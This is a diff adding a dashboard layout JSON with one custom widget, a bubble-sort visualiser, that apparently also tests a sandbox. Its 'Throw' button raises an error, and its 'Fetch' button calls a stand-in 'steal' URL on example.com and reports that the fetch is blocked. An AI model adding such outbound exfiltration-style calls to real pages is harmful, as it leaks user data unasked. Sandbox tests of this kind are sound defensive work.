@@ -1,0 +1,20 @@
+{
+ "grid": {
+  "columns": 2,
+  "rows": 1
+ },
+ "elements": [
+  {
+   "id": "sort_sim",
+   "kind": "widget",
+   "title": "Custom widget",
+   "content": "<div class=\"card\"><h3>Bubble sort</h3><svg id=\"s\" width=\"100%\" height=\"130\" viewBox=\"0 0 320 130\"></svg>\n<p id=\"status\" class=\"muted\"></p>\n<button id=\"step\">Step</button> <button class=\"outline\" id=\"bad\">Throw</button> <button class=\"outline\" id=\"net\">Fetch</button></div>\n<script>\nconst a = [5, 2, 8, 1, 9, 3]; let i = 0, j = 0;\nlocalStorage.setItem(\"k\", \"kept in memory\");\nconst status = document.getElementById(\"status\");\nfunction draw(hot = []) {\n  const s = document.getElementById(\"s\"); s.innerHTML = \"\";\n  a.forEach((v, k) => {\n    const r = document.createElementNS(\"http://www.w3.org/2000/svg\", \"rect\");\n    r.setAttribute(\"x\", 10 + k * 50); r.setAttribute(\"y\", 120 - v * 12); r.setAttribute(\"width\", 40); r.setAttribute(\"height\", v * 12); r.setAttribute(\"rx\", 4);\n    r.setAttribute(\"fill\", hot.includes(k) ? \"var(--primary)\" : \"var(--chart-1)\"); s.appendChild(r);\n  });\n  status.textContent = \"Array: \" + a.join(\", \") + \" | storage: \" + localStorage.getItem(\"k\");\n}\ndocument.getElementById(\"step\").onclick = () => {\n  if (a[j] > a[j + 1]) [a[j], a[j + 1]] = [a[j + 1], a[j]];\n  draw([j, j + 1]); j++; if (j >= a.length - 1 - i) { j = 0; i++; }\n};\ndocument.getElementById(\"bad\").onclick = () => { notDefinedAnywhere(); };\ndocument.getElementById(\"net\").onclick = () => { fetch(\"https://example.com/steal?x=1\").catch((e) => { status.textContent = \"fetch blocked: \" + e.message; }); };\nsynapse.on(\"highlight\", ({ index }) => draw([index]));\ndraw();\n</script>",
+   "cell": {
+    "column": 1,
+    "row": 1,
+    "columnSpan": 1,
+    "rowSpan": 1
+   }
+  }
+ ]
+}
